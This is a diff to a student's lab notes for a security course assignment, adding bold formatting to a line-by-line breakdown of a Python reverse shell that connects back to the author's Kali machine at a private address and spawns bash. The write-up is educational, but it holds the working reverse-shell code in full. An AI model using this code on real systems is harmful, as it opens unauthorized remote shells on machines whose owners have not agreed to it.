@@ -312,8 +312,8 @@ During this assignment I ran into some issues with figuring out how to get the f
 
 ### Assignment 8.2
 During this assignment I did not run into any serious issues. The command I used for the Pippin reverse shell was a bit different then what was suggested. The command I used sends the full reverse shell command directly in the URL, so everything happens in one request rather than creating a separate file that would have to be run separately. Here is a breakdown of the python command I used for the last deliverable:
-* import socket,subprocess,os: this imports the libraries that are needed, socket for network connections, subprocess to run shell commands, and os to manipulate file descriptors.
-* s=socket.socket(socket.AF_INET,socket.SOCK_STREAM): this creates a TCP socket, AF_INET means IPv4 and SOCK_STREAM means TCP
-* s.connect(("10.0.17.32",4449)): this connects that socket back to my Kali machine on port 4449
-* os.dup2(s.fileno(),0) os.dup2(s.fileno(),1) os.dup2(s.fileno(),2): this redirects the three standard streams which are 0, 1, and 2. 0 is stdin, 1 is stdout, and 2 is stderr, all three of these get pointed to the socket so that everything that is typed in nc gets sent as input, and all the output comes back to me.
-* subprocess.call("/bin/bash",shell=True): this spawns a bash shell using the OS to launch it, and because the previous lines already redirected all input and output to the socket, the shell appears in my Kali nc terminal instead of on the target machine.
+* **import socket,subprocess,os**: this imports the libraries that are needed, socket for network connections, subprocess to run shell commands, and os to manipulate file descriptors.
+* **s=socket.socket(socket.AF_INET,socket.SOCK_STREAM)**: this creates a TCP socket, AF_INET means IPv4 and SOCK_STREAM means TCP
+* **s.connect(("10.0.17.32",4449))**: this connects that socket back to my Kali machine on port 4449
+* **os.dup2(s.fileno(),0) os.dup2(s.fileno(),1) os.dup2(s.fileno(),2)**: this redirects the three standard streams which are 0, 1, and 2. 0 is stdin, 1 is stdout, and 2 is stderr, all three of these get pointed to the socket so that everything that is typed in nc gets sent as input, and all the output comes back to me.
+* **subprocess.call("/bin/bash",shell=True)**: this spawns a bash shell using the OS to launch it, and because the previous lines already redirected all input and output to the socket, the shell appears in my Kali nc terminal instead of on the target machine.
